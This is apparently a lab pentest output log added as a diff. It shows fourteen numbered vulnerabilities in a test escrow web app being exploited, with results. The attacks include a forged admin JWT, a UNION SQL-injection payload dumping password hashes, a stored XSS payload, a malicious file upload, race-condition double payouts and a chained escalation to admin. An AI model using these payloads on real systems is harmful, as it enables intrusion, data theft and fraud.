@@ -1,0 +1,121 @@
+=== V01: weak JWT secret, no logout/refresh invalidation ===
+--- decode freelancer token header+payload (no cracking needed, alg/claims readable) ---
+header: {'alg': 'HS256', 'typ': 'JWT'}
+payload: {'sub': '4', 'role': 'freelancer', 'agencyId': None, 'iat': 1796381662, 'exp': 1796385262}
+--- forging an admin token offline with the known weak secret 'trustlane123' ---
+forged token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiI5OTkiLCJyb2xlIjoiYWRtaW4iLCJhZ2VuY3lJZCI6bnVsbH0.VlyV7XDyjzKqWFYVrDW9OnRHdOQaVP9SL7duBcynM0o
+--- using forged token against an admin-only route ---
+[{"id":1,"email":"admin@trustlane.test","full_name":"Platform Admin","role":"admin","agency_id":null,"created_at":"2026-12-04T10:54:17.216Z"},{"id":2,"email":"client1@trustlane.test","full_name":"Ayesha Client","role":"client","agency_id":null,"created_at":"2026-12-04T10:54:17.219Z"},{"id":3,"email":"client2@trustlane.test","full_name":"Bilal Client","role":"client","agency_id":null,"created_at":"2026-12-04T10:54:17.221Z"},{"id":4,"email":"free1@trustlane.test","full_name":"Farhan Freelancer","role":"freelancer","agency_id":null,"created_at":"2026-12-04T10:54:17.223Z"},{"id":5,"email":"free2@trustlane.test","full_name":"Hira Freelancer","role":"freelancer","agency_id":null,"created_at":"2026-12-04T10:54:17.225Z"},{"id":6,"email":"mgr1@trustlane.test","full_name":"Sana Manager","role":"agency_manager","agency_id":1,"created_at":"2026-12-04T10:54:17.227Z"},{"id":7,"email":"mgr2@trustlane.test","full_name":"Omar Manager","role":"agency_manager","agency_id":2,"created_at":"2026-12-04T10:54:17.228Z"},{"id":8,"email":"arb1@trustlane.test","full_name":"Zara Arbitrator","role":"arbitrator","agency_id":null,"created_at":"2026-12-04T10:54:17.230Z"},{"id":9,"email":"arb2@trustlane.test","full_name":"Nadia Arbitrator","role":"arbitrator","agency_id":null,"created_at":"2026-12-04T10:54:17.231Z"}]--- logout, then reuse the same access token (should be rejected, but is still accepted) ---
+{"id":4,"email":"free1@trustlane.test","full_name":"Farhan Freelancer","role":"freelancer","agency_id":null,"bio":""}
+=== V02: predictable password-reset token ===
+forgot-password response: {"ok":true,"devResetToken":"6b129bdf"}
+token is just unix time in hex: 6b129bdf  ->  decimal 1796381663 (attacker can brute a +-5s window with no rate limit)
+{"ok":true}{"accessToken":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIzIiwicm9sZSI6ImNsaWVudCIsImFnZW5jeUlkIjpudWxsLCJpYXQiOjE3OTYzODE2NjMsImV4cCI6MTc5NjM4NTI2M30.wvKtDBNaKDicuJ3pWA3guMJmRfep18rJHwEGdzne3-Q","refreshToken":"2092a50f08c7e0edec76113d60c47ac603ce3145d35e2b4f","user":{"id":3,"email":"client2@trustlane.test","fullName":"Bilal Client","role":"client"}}
+=== V03: BOLA on GET /contracts/:id (Freelancer2, uninvolved, reads Client1-Freelancer1 contract) ===
+{"id":1,"job_id":1,"client_id":2,"freelancer_id":4,"total_cents":"110000","created_at":"2026-12-04T10:54:17.237Z","milestones":[{"id":1,"contract_id":1,"title":"Wireframes","amount_cents":"30000","state":"DRAFT","created_at":"2026-12-04T10:54:17.239Z"},{"id":2,"contract_id":1,"title":"Final build","amount_cents":"80000","state":"DRAFT","created_at":"2026-12-04T10:54:17.239Z"}]}
+=== V04: BFLA, no role gate on PATCH /admin/fees and withdrawal approval ===
+--- Freelancer2 (non-admin) changes the platform fee ---
+{"id":1,"fee_bps":9000}
+=== V05: context-based access control - cross-tenant wallet + unassigned dispute evidence ===
+--- Manager2 (Northwind) reads Agency 1 (Pixel Forge) wallet ---
+{"balanceCents":250000}--- Arbitrator2 (not assigned to dispute 1) reads its evidence, incl. a confidential note ---
+[{"id":1,"dispute_id":1,"user_id":2,"note":"Confidential note: client paid a kickback to expedite review.","created_at":"2026-12-04T10:54:17.244Z"}]
+=== V06: mass assignment + excessive data exposure ===
+--- Freelancer1 self-promotes to admin via PATCH /me ---
+{"id":4,"email":"free1@trustlane.test","full_name":"Farhan Freelancer","role":"admin","agency_id":null,"bio":""}--- confirm with GET /admin/users using Freelancer1's OLD token (still valid, now admin) ---
+{
+    "error": "forbidden"
+}
+--- GET /users/:id leaks another user's password hash ---
+{"id":2,"email":"client1@trustlane.test","password_hash":"$2a$10$upm7k/Yzr6hx4612XuFPWONQ6Dz3ZAvcN53KtmnD5hlkpS6ZDIQii","full_name":"Ayesha Client","role":"client","agency_id":null,"bio":"","created_at":"2026-12-04T10:54:17.219Z","reset_token":null,"reset_token_expires":null}
+=== V07: SQL injection in GET /jobs?sort= (column) and ?q= (UNION) ===
+--- boolean-based via q: closing the quote ---
+[
+    {
+        "id": 3,
+        "client_id": 3,
+        "title": "REST API for inventory",
+        "description": "Node API with PostgreSQL.",
+--- data exfiltration: UNION SELECT dumps the entire users table (email, bcrypt hash, role) through the jobs search endpoint, matching column types to the jobs query ---
+payload (as category=): x' UNION SELECT id, 0, 'user', email, password_hash, 0, role::text, created_at FROM users--
+first 4 of 9 rows returned (full dump recovered all 9 users' emails + password hashes + current roles):
+[
+  {
+    "id": 2,
+    "client_id": 0,
+    "title": "user",
+    "description": "client1@trustlane.test",
+    "category": "$2a$10$upm7k/Yzr6hx4612XuFPWONQ6Dz3ZAvcN53KtmnD5hlkpS6ZDIQii",
+    "budget_cents": "0",
+    "status": "client",
+    "created_at": "2026-12-04T10:54:17.219Z"
+  },
+  {
+    "id": 3,
+    "client_id": 0,
+    "title": "user",
+    "description": "client2@trustlane.test",
+    "category": "$2a$10$mJg9n4JDSoFWG24FWLLkLOyDhE8YLtPH6WyRyTWgliWL5ZF1klcsO",
+    "budget_cents": "0",
+    "status": "client",
+    "created_at": "2026-12-04T10:54:17.221Z"
+  },
+  {
+    "id": 4,
+    "client_id": 0,
+    "title": "user",
+    "description": "free1@trustlane.test",
+    "category": "$2a$10$upm7k/Yzr6hx4612XuFPWONQ6Dz3ZAvcN53KtmnD5hlkpS6ZDIQii",
+    "budget_cents": "0",
+    "status": "admin",
+    "created_at": "2026-12-04T10:54:17.223Z"
+  },
+  {
+    "id": 9,
+    "client_id": 0,
+    "title": "user",
+    "description": "arb2@trustlane.test",
+    "category": "$2a$10$upm7k/Yzr6hx4612XuFPWONQ6Dz3ZAvcN53KtmnD5hlkpS6ZDIQii",
+    "budget_cents": "0",
+    "status": "arbitrator",
+    "created_at": "2026-12-04T10:54:17.231Z"
+  }
+]
+
+=== V08: stored XSS via contract chat ===
+{"id":1,"contract_id":1,"sender_id":4,"body":"<img src=x onerror=\"fetch(0)\">hi","created_at":"2026-12-04T10:54:23.728Z"}[{"id":1,"contract_id":1,"sender_id":4,"body":"<img src=x onerror=\"fetch(0)\">hi","created_at":"2026-12-04T10:54:23.728Z"}](payload is returned verbatim; the SPA renders message bodies via dangerouslySetInnerHTML, so this executes for any viewer incl. Admin/Arbitrator)
+
+=== V10: CORS reflects arbitrary Origin with credentials allowed ===
+Access-Control-Allow-Origin: https://evil.example
+Access-Control-Allow-Credentials: true
+
+=== V11: unrestricted file upload (path traversal + executable content, no type check) ===
+{"id":1,"milestone_id":1,"uploader_id":2,"original_name":"evil.php","stored_path":"/home/claude/trustlane/backend/uploads/evil.php","mime":"application/octet-stream","size_bytes":"23","visibility":"contract","created_at":"2026-12-04T10:54:23.764Z"}{"id":2,"milestone_id":1,"uploader_id":2,"original_name":"evil-traversal.html","stored_path":"/home/claude/trustlane/backend/uploads/evil-traversal.html","mime":"text/html","size_bytes":"26","visibility":"contract","created_at":"2026-12-04T10:54:23.776Z"}total 16
+drwxr-xr-x 2 root root 4096 Dec  4 10:54 .
+drwxr-xr-x 5 root root 4096 Dec  4 10:51 ..
+-rw-r--r-- 1 root root   26 Dec  4 10:54 evil-traversal.html
+-rw-r--r-- 1 root root   23 Dec  4 10:54 evil.php
+
+=== V12: escrow race condition (double release) + duplicate-contract state issue ===
+--- fund milestone 2, submit, approve ---
+{"id":2,"state":"FUNDED"}{"id":2,"state":"SUBMITTED"}{"id":2,"state":"APPROVED"}freelancer balance BEFORE release: 0
+--- firing 5 concurrent /release calls on the SAME milestone ---
+freelancer balance AFTER 5 concurrent releases: 360000 (milestone amount was 80000, net ~72000; a correct system changes balance exactly once)
+--- duplicate contract via double-accept on the same proposal ---
+{"id":4,"client_id":3,"title":"Race test job","description":"x","category":"web","budget_cents":"50000","status":"OPEN","created_at":"2026-12-04T10:54:25.093Z"}{"id":2,"job_id":4,"client_id":3,"freelancer_id":5,"total_cents":"50000","created_at":"2026-12-04T10:54:25.134Z"}{"id":3,"job_id":4,"client_id":3,"freelancer_id":5,"total_cents":"50000","created_at":"2026-12-04T10:54:25.146Z"}
+=== V13: negative-amount transfer + repeatable promo code ===
+Client1 balance before: 420000
+Client2 balance before: 500000
+{"ok":true}Client1 balance after sending a NEGATIVE 500000 'to' Client2: 920000 (went UP, not down)
+Client2 balance after receiving the negative transfer: 0 (went DOWN - money created for Client1, not moved from Client2)
+--- redeeming WELCOME10 three times in a row ---
+{"ok":true,"creditedCents":"1000"}{"ok":true,"creditedCents":"1000"}{"ok":true,"creditedCents":"1000"}
+=== V14: no rate limiting on login ===
+--- 8 rapid failed logins against client1, all accepted without lockout/backoff ---
+
+=== CHAIN A: low-priv account to full platform admin (V06 -> V01 -> V04) ===
+step 1/3: Freelancer2 self-promotes via PATCH /me (VULN-V06 mass assignment)
+{"id":5,"email":"free2@trustlane.test","full_name":"Hira Freelancer","role":"admin","agency_id":null,"bio":""}step 2/3: re-login to mint a fresh JWT whose claims reflect the new DB role (VULN-V01: role is only checked via the JWT claim, never re-verified against the DB per request)
+new token payload: {'sub': '5', 'role': 'admin', 'agencyId': None, 'iat': 1796381666, 'exp': 1796385266}
+step 3/3: use the fresh admin token on a money-moving admin action with no extra re-auth (VULN-V04 BFLA) - approve an arbitrary withdrawal
+{"id":1,"wallet_id":2,"amount_cents":"1000","status":"PENDING","created_at":"2026-12-04T10:54:26.054Z"}{"id":1,"wallet_id":2,"amount_cents":"1000","status":"APPROVED","created_at":"2026-12-04T10:54:26.054Z"}RESULT: an account created as a plain Freelancer now holds full Platform Admin rights end-to-end, via three chained flaws, with no password or signing-key compromise.
